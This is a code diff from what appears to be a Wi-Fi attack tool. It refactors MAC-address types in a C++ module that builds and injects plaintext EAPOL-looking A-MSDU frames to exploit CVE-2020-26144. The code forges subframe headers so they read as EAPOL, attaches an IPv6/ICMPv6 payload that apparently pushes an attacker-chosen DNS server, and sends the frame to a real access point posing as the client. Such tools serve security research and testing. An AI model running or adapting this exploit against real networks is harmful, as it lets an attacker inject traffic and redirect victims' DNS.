@@ -93,12 +93,12 @@ void AmsduAttack::handle_rx_rogue_chan(const unique_ptr<PDU> &pdu, const frame_r
 // CVE-2020-26144 - plaintext EAPOL-looking A-MSDU injection
 // A-MSDU subframe:  dst(6) + src(6) + len(2) + data + padding
 vector<uint8_t> AmsduAttack::build_subframe(
-    const HWAddress<6> &dst, const HWAddress<6> &src,
+    const MacAddr &dst, const MacAddr &src,
     const vector<uint8_t> &data, const bool last)
 {
     vector<uint8_t> sf;
-    sf.insert(sf.end(), dst.begin(), dst.end());
-    sf.insert(sf.end(), src.begin(), src.end());
+    sf.insert(sf.end(), dst.bytes.begin(), dst.bytes.end());
+    sf.insert(sf.end(), src.bytes.begin(), src.bytes.end());
     uint16_t len = static_cast<uint16_t>(data.size());
     sf.push_back(len >> 8);
     sf.push_back(len & 0xFF);
@@ -172,14 +172,14 @@ vector<uint8_t> AmsduAttack::build_amsdu_payload() const {
     ipv6.insert(ipv6.end(), icmpv6.begin(), icmpv6.end());
     vector sf2_data(SNAP_IPV6, SNAP_IPV6 + 8);
     sf2_data.insert(sf2_data.end(), ipv6.begin(), ipv6.end());
-    const HWAddress<6> bcast("ff:ff:ff:ff:ff:ff");
-    const HWAddress<6> ap_mac(ap.get(SK::mac));
+    const MacAddr bcast("ff:ff:ff:ff:ff:ff");
+    const MacAddr ap_mac = ap.get(SK::mac);
     auto sf2 = build_subframe(bcast, ap_mac, sf2_data, true);
     // ---- subframe 1: EAPOL-looking (first 8 bytes = AA AA 03 00 00 00 88 8E) ----
     // dest MAC bytes 0-5 = AA:AA:03:00:00:00 (first 6 bytes of LLC/SNAP EAPOL)
     // src MAC bytes 0-1 = 88:8E               (last 2 bytes of LLC/SNAP EAPOL EtherType)
-    const HWAddress<6> sf1_dst("aa:aa:03:00:00:00");
-    const HWAddress<6> sf1_src("88:8e:00:00:00:00");
+    const MacAddr sf1_dst("aa:aa:03:00:00:00");
+    const MacAddr sf1_src("88:8e:00:00:00:00");
     const vector<uint8_t> sf1_data = {0x00, 0x00, 0x00, 0x00};  // minimal data
     auto sf1 = build_subframe(sf1_dst, sf1_src, sf1_data, false);
     vector<uint8_t> payload;
@@ -191,11 +191,11 @@ void AmsduAttack::inject_amsdu_26144() {
     if(!inject_eapol_amsdu || cve26144_injected_) return;
     cve26144_injected_ = true;
     log(LogLevel::INFO, "A-MSDU CVE-2020-26144: injecting plaintext EAPOL A-MSDU -> real AP (dns={})", attacker_dns_v6);
-    const auto ap_mac = HWAddress<6>(ap.get(SK::mac));
+    const MacAddr ap_mac = ap.get(SK::mac);
     const auto client_mac = client_state.get_mac();
     // Dot11QoSData: client -> AP (toDS=1, fromDS=0)
-    Dot11QoSData frame(ap_mac, tins_mac(client_mac));
-    frame.addr3(ap_mac);
+    Dot11QoSData frame(tins_mac(ap_mac), tins_mac(client_mac));
+    frame.addr3(tins_mac(ap_mac));
     frame.to_ds(1);
     frame.from_ds(0);
     // A-MSDU Present = bit 7 of QoS Control byte 0 (little-endian: 0x0080)
